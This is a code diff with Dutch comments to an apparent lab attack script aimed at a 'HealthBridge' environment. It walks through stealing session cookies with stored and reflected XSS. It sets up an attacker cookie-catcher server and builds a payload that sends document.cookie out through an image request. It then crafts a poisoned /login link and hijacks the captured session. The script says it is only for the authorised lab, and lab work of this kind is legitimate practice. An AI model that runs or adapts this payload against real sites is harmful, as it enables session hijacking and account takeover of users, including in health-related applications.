@@ -8,8 +8,9 @@ automatisch mee in en toont als wie.
 
 Stappen:
   1. Start de cookie-catcher (aanvallersserver) en laat hem luisteren.
-  2. Plant de stored-XSS payload via /notes (aanvaller logt in via SQLi-bypass).
-  3. WACHT — nu log jij in een browser in als een slachtoffer en open "Berichten".
+  2. Reflected-vector: bouw een geprepareerde login-link (/login?msg=<payload>).
+     Banner/notes-vector: plant de stored-XSS payload (aanvaller logt in met geldige creds).
+  3. WACHT — nu log jij in een browser in via de link / als slachtoffer.
   4. De cookie wordt opgevangen -> aanvaller neemt de sessie automatisch over.
 
 Alleen voor de eigen, geautoriseerde HealthBridge-labomgeving.
@@ -128,7 +129,7 @@ def reflected_link(base: str, catcher_url: str) -> str:
         f"new Image().src='{catcher_url}?c='+encodeURIComponent(document.cookie);"
         "setTimeout(function(){location='/dashboard';},300);});});});</script>"
     )
-    return f"{base}/?msg={quote(payload)}"
+    return f"{base}/login?msg={quote(payload)}"
 
 
 def hijack(base: str, cookie_value: str) -> tuple[bool, str]:
